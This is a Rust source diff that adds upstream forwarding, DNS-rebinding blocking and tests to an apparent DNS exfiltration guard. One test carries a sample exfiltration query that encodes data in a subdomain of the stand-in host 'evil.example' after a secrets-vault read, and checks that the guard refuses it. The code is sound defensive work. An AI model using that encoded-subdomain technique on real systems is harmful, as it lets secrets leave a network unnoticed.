@@ -1,7 +1,9 @@
 //! RFC 1035 DNS exfiltration guard, Shannon entropy analyzer, and bounded UDP DNS server.
 
+use crate::dns_forward::{self, ForwardError, Forwarder};
 use crate::evaluator::Evaluator;
 use crate::lattice::{Confidentiality, SecurityLabel};
+use crate::policy::OriginRole;
 use crate::store::{client_key_for, ProtocolKind, Verdict};
 use chrono::{DateTime, Utc};
 use std::io::ErrorKind;
@@ -12,6 +14,8 @@ use std::thread::{self, JoinHandle};
 use std::time::{Duration, Instant};
 
 const DNS_HEADER_LEN: usize = 12;
+const SERVFAIL: u8 = 2;
+const REFUSED: u8 = 5;
 const MAX_DNS_PACKET_LEN: usize = 4096;
 const MAX_DNS_LABEL_LEN: usize = 63;
 const MAX_DNS_WIRE_NAME_LEN: usize = 255;
@@ -317,6 +321,16 @@ pub fn evaluate_dns_query(
     packet: &[u8],
     now: DateTime<Utc>,
 ) -> Result<DnsEvalOutcome, String> {
+    evaluate_for_session(evaluator, session_id, agent_name, packet, now).map(|(outcome, _)| outcome)
+}
+
+fn evaluate_for_session(
+    evaluator: &Evaluator,
+    session_id: &str,
+    agent_name: &str,
+    packet: &[u8],
+    now: DateTime<Utc>,
+) -> Result<(DnsEvalOutcome, AuditContext), String> {
     let started = Instant::now();
     let sid_trimmed = session_id.trim();
     let use_high_water = sid_trimmed.is_empty() || sid_trimmed == "*";
@@ -352,6 +366,16 @@ pub fn evaluate_dns_query_from_client(
     packet: &[u8],
     now: DateTime<Utc>,
 ) -> Result<DnsEvalOutcome, String> {
+    evaluate_for_client(evaluator, client_ip, agent_name, packet, now).map(|(outcome, _)| outcome)
+}
+
+fn evaluate_for_client(
+    evaluator: &Evaluator,
+    client_ip: IpAddr,
+    agent_name: &str,
+    packet: &[u8],
+    now: DateTime<Utc>,
+) -> Result<(DnsEvalOutcome, AuditContext), String> {
     let started = Instant::now();
     let key = client_key_for(client_ip);
     let (label, audit_session) = match evaluator.store().client_label(&key, now) {
@@ -372,6 +396,14 @@ pub fn evaluate_dns_query_from_client(
     )
 }
 
+/// What a later event about the same query needs to be attributed correctly.
+struct AuditContext {
+    session: String,
+    label: SecurityLabel,
+    origin_name: String,
+    origin_role: OriginRole,
+}
+
 fn evaluate_dns_with_label(
     evaluator: &Evaluator,
     label: SecurityLabel,
@@ -380,7 +412,7 @@ fn evaluate_dns_with_label(
     packet: &[u8],
     now: DateTime<Utc>,
     started: Instant,
-) -> Result<DnsEvalOutcome, String> {
+) -> Result<(DnsEvalOutcome, AuditContext), String> {
     let (query, raw_labels) = parse_dns_query_detailed(packet)?;
     let policy = evaluator.policy();
     let origin = policy.classify_host(&query.qname);
@@ -482,6 +514,20 @@ fn evaluate_dns_with_label(
                 label, query.qname, query.max_label_len, query.max_label_entropy
             ),
         )
+    } else if !policy.dns.upstream.is_empty()
+        && !dns_forward::is_forwardable(packet, query.qtype, query.qclass)
+    {
+        (
+            false,
+            5u8,
+            "dns_type_not_forwarded".to_string(),
+            format!(
+                "DNS REFUSED for '{}': {} queries (class {}) are not forwarded upstream",
+                query.qname,
+                qtype_name(query.qtype),
+                query.qclass
+            ),
+        )
     } else {
         let rule = if allowlisted {
             "dns_allowlist"
@@ -531,19 +577,28 @@ fn evaluate_dns_with_label(
         now,
     );
 
-    Ok(DnsEvalOutcome {
-        allowed,
-        rcode,
-        rule_id,
-        reason,
-        query,
-    })
+    Ok((
+        DnsEvalOutcome {
+            allowed,
+            rcode,
+            rule_id,
+            reason,
+            query,
+        },
+        AuditContext {
+            session: audit_session.to_string(),
+            label,
+            origin_name: origin.name,
+            origin_role: origin.role,
+        },
+    ))
 }
 
 /// Spawn a bounded UDP DNS enforcement server that polls `stop` every 100ms,
 /// silently drops packets with `n < 12` or `QR == 1` (preventing UDP amplification/loops),
 /// returns header-only 12-byte `FORMERR` on malformed queries, `RCODE=5` on blocked
-/// queries, and `RCODE=0` (`127.0.0.1` for `QTYPE=A`) on allowed queries.
+/// queries, and `RCODE=0` (`127.0.0.1` for `QTYPE=A`) on allowed queries. When the policy
+/// sets `dns.upstream`, allowed queries are resolved there instead.
 pub fn spawn_dns_server(
     bind_addr: &str,
     evaluator: Arc<Evaluator>,
@@ -589,6 +644,14 @@ fn spawn_dns_loop(
     default_agent: String,
     stop: Arc<AtomicBool>,
 ) -> Result<(SocketAddr, JoinHandle<()>), String> {
+    let upstream = &evaluator.policy().dns.upstream;
+    let forwarder = if upstream.is_empty() {
+        None
+    } else {
+        let addr = dns_forward::parse_upstream(upstream)
+            .map_err(|e| format!("invalid dns.upstream: {e}"))?;
+        Some(Arc::new(Forwarder::new(addr)))
+    };
     let socket =
         UdpSocket::bind(bind_addr).map_err(|e| format!("bind DNS UDP {bind_addr}: {e}"))?;
     let local_addr = socket
@@ -598,6 +661,7 @@ fn spawn_dns_loop(
         .set_read_timeout(Some(Duration::from_millis(100)))
         .map_err(|e| format!("set DNS read timeout: {e}"))?;
     let _ = socket.set_write_timeout(Some(Duration::from_millis(1000)));
+    let socket = Arc::new(socket);
 
     let handle = thread::Builder::new()
         .name("netdift-dns".to_string())
@@ -613,10 +677,14 @@ fn spawn_dns_loop(
                         }
                         let pkt = &buf[..n];
                         let result = match &mode {
-                            DnsSessionMode::Fixed(sid) => {
-                                evaluate_dns_query(&evaluator, sid, &default_agent, pkt, Utc::now())
-                            }
-                            DnsSessionMode::PerClient => evaluate_dns_query_from_client(
+                            DnsSessionMode::Fixed(sid) => evaluate_for_session(
+                                &evaluator,
+                                sid,
+                                &default_agent,
+                                pkt,
+                                Utc::now(),
+                            ),
+                            DnsSessionMode::PerClient => evaluate_for_client(
                                 &evaluator,
                                 peer.ip(),
                                 &default_agent,
@@ -625,18 +693,26 @@ fn spawn_dns_loop(
                             ),
                         };
                         let resp = match result {
-                            Ok(outcome) => {
-                                if outcome.allowed {
-                                    let ipv4 = if outcome.query.qtype == 1 {
-                                        Some([127, 0, 0, 1])
-                                    } else {
-                                        None
+                            Ok((outcome, audit)) if outcome.allowed => match &forwarder {
+                                Some(forwarder) => {
+                                    let job = ForwardJob {
+                                        packet: pkt.to_vec(),
+                                        peer,
+                                        agent: default_agent.clone(),
+                                        outcome,
+                                        audit,
                                     };
-                                    build_dns_response(pkt, 0, ipv4)
-                                } else {
-                                    build_dns_response(pkt, outcome.rcode, None)
+                                    if job.spawn(forwarder, &evaluator, &socket) {
+                                        continue;
+                                    }
+                                    build_dns_response(pkt, SERVFAIL, None)
                                 }
-                            }
+                                None => {
+                                    let ipv4 = (outcome.query.qtype == 1).then_some([127, 0, 0, 1]);
+                                    build_dns_response(pkt, 0, ipv4)
+                                }
+                            },
+                            Ok((outcome, _)) => build_dns_response(pkt, outcome.rcode, None),
                             Err(_) => build_dns_header_only_error(pkt, 1), // Header-only FORMERR
                         };
                         let _ = socket.send_to(&resp, peer);
@@ -659,6 +735,80 @@ fn spawn_dns_loop(
         .map_err(|e| format!("spawn DNS thread: {e}"))?;
 
     Ok((local_addr, handle))
+}
+
+/// An allowed query on its way to the upstream resolver.
+struct ForwardJob {
+    packet: Vec<u8>,
+    peer: SocketAddr,
+    agent: String,
+    outcome: DnsEvalOutcome,
+    audit: AuditContext,
+}
+
+impl ForwardJob {
+    /// Resolve on a separate thread, so a slow name cannot delay other clients. Returns
+    /// `false` when too many lookups are already running.
+    fn spawn(
+        self,
+        forwarder: &Arc<Forwarder>,
+        evaluator: &Arc<Evaluator>,
+        socket: &Arc<UdpSocket>,
+    ) -> bool {
+        let Some(slot) = forwarder.acquire() else {
+            forwarder.warn("too many lookups in progress; answering SERVFAIL");
+            return false;
+        };
+        let forwarder = Arc::clone(forwarder);
+        let evaluator = Arc::clone(evaluator);
+        let socket = Arc::clone(socket);
+        thread::Builder::new()
+            .name("netdift-dns-forward".to_string())
+            .spawn(move || {
+                let _slot = slot;
+                let resp = self.resolve(&forwarder, &evaluator);
+                let _ = socket.send_to(&resp, self.peer);
+            })
+            .is_ok()
+    }
+
+    fn resolve(&self, forwarder: &Forwarder, evaluator: &Evaluator) -> Vec<u8> {
+        let Some(question_end) = find_first_question_end(&self.packet) else {
+            return build_dns_response(&self.packet, SERVFAIL, None);
+        };
+        let started = Instant::now();
+        let block_private_ips = self.audit.origin_role == OriginRole::External;
+        match forwarder.resolve(&self.packet, question_end, block_private_ips) {
+            Ok(resp) => resp,
+            Err(ForwardError::Upstream(_)) => build_dns_response(&self.packet, SERVFAIL, None),
+            Err(ForwardError::Rebinding(ip)) => {
+                let query = &self.outcome.query;
+                evaluator.store().record_event(
+                    &self.audit.session,
+                    &self.agent,
+                    ProtocolKind::Dns,
+                    &format!("DNS:{}", qtype_name(query.qtype)),
+                    &query.qname,
+                    &format!("answer={ip}"),
+                    &self.audit.origin_name,
+                    None,
+                    Verdict::Block,
+                    "dns_private_ip_block",
+                    &format!(
+                        "DNS REFUSED: external name '{}' resolved to private/loopback/IMDS IP {ip}",
+                        query.qname
+                    ),
+                    self.audit.label,
+                    self.audit.label,
+                    None,
+                    None,
+                    started.elapsed().as_micros().min(u64::MAX as u128) as u64,
+                    Utc::now(),
+                );
+                build_dns_response(&self.packet, REFUSED, None)
+            }
+        }
+    }
 }
 
 fn find_first_question_end(packet: &[u8]) -> Option<usize> {
@@ -703,9 +853,170 @@ fn qtype_name(qtype: u16) -> String {
     }
 }
 
+/// Entry points for `cargo fuzz` targets. Not a stable API.
+#[cfg(feature = "fuzzing")]
+#[doc(hidden)]
+pub mod fuzzing {
+    use super::*;
+
+    /// Check an upstream reply against a fixed query for `www.example.com`. The question is
+    /// supplied here so the fuzzer spends its time on the records.
+    pub fn parse_upstream_reply(qtype: u16, flags: [u8; 2], counts: [u8; 2], records: &[u8]) {
+        let query = build_dns_query(0x1234, "www.example.com", qtype).expect("static query");
+        let mut reply = query.clone();
+        reply[2] = 0x80 | flags[0];
+        reply[3] = flags[1];
+        reply[7] = counts[0];
+        reply[9] = counts[1];
+        reply.extend_from_slice(records);
+        dns_forward::fuzz_reply(&query, query.len(), &reply);
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    type SeenQueries = Arc<std::sync::Mutex<Vec<Vec<u8>>>>;
+
+    /// Answers every query with `ip`, delaying names that start with "slow", and records
+    /// the raw queries it saw.
+    fn stub_upstream(ip: [u8; 4]) -> (SocketAddr, SeenQueries) {
+        let socket = Arc::new(UdpSocket::bind("127.0.0.1:0").unwrap());
+        let addr = socket.local_addr().unwrap();
+        let seen = SeenQueries::default();
+        let log = Arc::clone(&seen);
+        thread::spawn(move || {
+            let mut buf = [0u8; 1500];
+            while let Ok((n, peer)) = socket.recv_from(&mut buf) {
+                let query = buf[..n].to_vec();
+                log.lock().unwrap().push(query.clone());
+                let socket = Arc::clone(&socket);
+                thread::spawn(move || {
+                    if parse_dns_query(&query).unwrap().qname.starts_with("slow") {
+                        thread::sleep(Duration::from_millis(1500));
+                    }
+                    let _ = socket.send_to(&build_dns_response(&query, 0, Some(ip)), peer);
+                });
+            }
+        });
+        (addr, seen)
+    }
+
+    fn forwarding_guard(upstream: SocketAddr) -> (Arc<Evaluator>, Arc<AtomicBool>, UdpSocket) {
+        let mut policy = PolicyConfig::default();
+        policy.dns.upstream = upstream.to_string();
+        let codec =
+            Arc::new(ProvenanceCodec::new(b"netdift-dns-unit-test-secret-key!", 8).expect("codec"));
+        let store = SessionStore::new(120, 500);
+        let eval = Arc::new(Evaluator::new(Arc::new(policy), codec, store));
+        let stop = Arc::new(AtomicBool::new(false));
+        let (addr, _) = spawn_dns_server_per_client(
+            "127.0.0.1:0",
+            Arc::clone(&eval),
+            "agent-fwd".to_string(),
+            Arc::clone(&stop),
+        )
+        .expect("spawn");
+        let client = UdpSocket::bind("127.0.0.1:0").unwrap();
+        client.connect(addr).unwrap();
+        client
+            .set_read_timeout(Some(Duration::from_secs(8)))
+            .unwrap();
+        (eval, stop, client)
+    }
+
+    fn ask(client: &UdpSocket, packet: &[u8]) -> Vec<u8> {
+        client.send(packet).unwrap();
+        let mut buf = [0u8; 1500];
+        let n = client.recv(&mut buf).expect("reply");
+        buf[..n].to_vec()
+    }
+
+    fn has_rule(eval: &Evaluator, rule: &str) -> bool {
+        let snapshot = eval.store().snapshot(Utc::now());
+        snapshot.recent_events.iter().any(|e| e.rule_id == rule)
+    }
+
+    #[test]
+    fn forwarding_resolves_allowed_queries_and_never_sends_blocked_ones() {
+        let (upstream, seen) = stub_upstream([93, 184, 216, 34]);
+        let (eval, stop, client) = forwarding_guard(upstream);
+
+        let resp = ask(
+            &client,
+            &build_dns_query(0x7001, "Docs.example.com", 1).unwrap(),
+        );
+        assert_eq!(resp[..2], [0x70, 0x01]);
+        assert_eq!(resp[3] & 0x0F, 0);
+        assert_eq!(resp[resp.len() - 4..], [93, 184, 216, 34]);
+        assert_eq!(seen.lock().unwrap().len(), 1);
+
+        let txt = build_dns_query(0x7002, "docs.example.com", 16).unwrap();
+        assert_eq!(ask(&client, &txt)[3] & 0x0F, REFUSED);
+        assert!(has_rule(&eval, "dns_type_not_forwarded"));
+
+        let now = Utc::now();
+        let vault = eval.policy().classify_host("vault.internal");
+        assert!(eval.store().bind_client("s", "a", "loopback", now));
+        eval.record_ingress_response("s", "a", &vault, "vault.internal", "GET", "/v1", now);
+        let exfil = build_dns_query(3, "c2tfbGl2ZV85ZjhhN2I2YzVkNGUzZjJh.evil.example", 1).unwrap();
+        assert_eq!(ask(&client, &exfil)[3] & 0x0F, REFUSED);
+        assert!(has_rule(&eval, "dns_entropy_exfil"));
+
+        assert_eq!(seen.lock().unwrap().len(), 1, "blocked queries stay local");
+        stop.store(true, Ordering::Relaxed);
+    }
+
+    #[test]
+    fn forwarding_blocks_external_names_that_resolve_to_private_addresses() {
+        let (upstream, _) = stub_upstream([169, 254, 169, 254]);
+        let (eval, stop, client) = forwarding_guard(upstream);
+
+        let resp = ask(&client, &build_dns_query(1, "rebind.example", 1).unwrap());
+        assert_eq!(resp[3] & 0x0F, REFUSED);
+        assert_eq!(resp[6..8], [0, 0]);
+        assert!(has_rule(&eval, "dns_private_ip_block"));
+
+        // Classified internal origins are expected to use private addresses.
+        let resp = ask(&client, &build_dns_query(2, "vault.internal", 1).unwrap());
+        assert_eq!(resp[3] & 0x0F, 0);
+        assert_eq!(resp[resp.len() - 4..], [169, 254, 169, 254]);
+        stop.store(true, Ordering::Relaxed);
+    }
+
+    #[test]
+    fn slow_or_silent_upstreams_do_not_block_other_queries() {
+        let (upstream, _) = stub_upstream([8, 8, 8, 8]);
+        let (_eval, stop, client) = forwarding_guard(upstream);
+        client
+            .send(&build_dns_query(1, "slow.example", 1).unwrap())
+            .unwrap();
+        let resp = ask(&client, &build_dns_query(2, "fast.example", 1).unwrap());
+        assert_eq!(resp[..2], [0, 2], "fast answer arrives first");
+        stop.store(true, Ordering::Relaxed);
+
+        let silent = UdpSocket::bind("127.0.0.1:0").unwrap();
+        let (_eval, stop, client) = forwarding_guard(silent.local_addr().unwrap());
+        let resp = ask(&client, &build_dns_query(3, "docs.example.com", 1).unwrap());
+        assert_eq!(resp[..2], [0, 3]);
+        assert_eq!(resp[3] & 0x0F, SERVFAIL);
+        stop.store(true, Ordering::Relaxed);
+    }
+
+    #[test]
+    fn policy_rejects_unusable_upstreams() {
+        for (upstream, ok) in [
+            ("1.1.1.1", true),
+            ("resolver.example", false),
+            ("127.0.0.1:5353", false),
+            ("1.1.1.1:0", false),
+        ] {
+            let mut policy = PolicyConfig::default();
+            policy.dns.upstream = upstream.to_string();
+            assert_eq!(policy.validate().is_ok(), ok, "{upstream}");
+        }
+    }
     use crate::policy::PolicyConfig;
     use crate::provenance::ProvenanceCodec;
     use crate::store::SessionStore;
